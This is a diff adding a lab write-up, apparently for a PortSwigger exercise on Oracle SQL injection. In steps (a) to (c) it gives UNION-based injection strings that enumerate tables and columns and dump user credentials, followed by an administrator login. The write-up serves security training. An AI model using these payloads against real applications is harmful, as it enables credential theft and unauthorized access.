@@ -124,6 +124,45 @@
 
 ***
 
+# LAB - 6
+## SQL injection attack, listing the database contents on Oracle
+
+- About
+  - The results from the query are returned in the application's response, so we are using a UNION attack to retrieve data from other tables.
+  - The application has a login function, and the database contains a table that holds usernames and passwords.
+  - We are determining the name of this table and the columns it contains, then retrieving the contents of the table to obtain the username and password of all users.
+  - To solve the lab, logging in as the administrator user.
+
+**(a)** First we list the tables
+
+  - `category=Pets'+union+select+table_name,null+from+all_tables--`
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/7a386f8c-71c6-430f-806c-de69f2ade653)
+
+**(b)** Then we check for users' table 
+  
+  - `category=Pets%27+union+select+column_name,null+from+all_tab_columns+where+table_name=%27USERS_PJXZUN%27--` 
+
+  - Now we get the Credentials
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/2bd3431e-b28e-4cdd-989d-0776407de2dd)
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/31b9c264-b82d-4917-ba36-8d35c92532b0)
+
+**(c)** Now we enumerate all user credentials by above info
+
+  - `category=Pets'+union+select+USERNAME_QEEVWD,+PASSWORD_EPOMRV+from+USERS_PJXZUN--`
+  - We got the user Credentials
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/1b6b7bb4-98d5-4dcc-bfd4-26a17a7e3a79)
+
+**(e)** Now we are trying to Login as administrator with the password generated
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/6e4d7008-4fe7-4c67-8d5e-c53a7388050a)
+
+  - Logged in successfully as an `administrator` : 
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/970f6d1d-bed4-413e-bb59-85697a1049d6)
+
 
 # LAB - 7 
 ## SQL injection UNION attack, determining the number of columns returned by the query
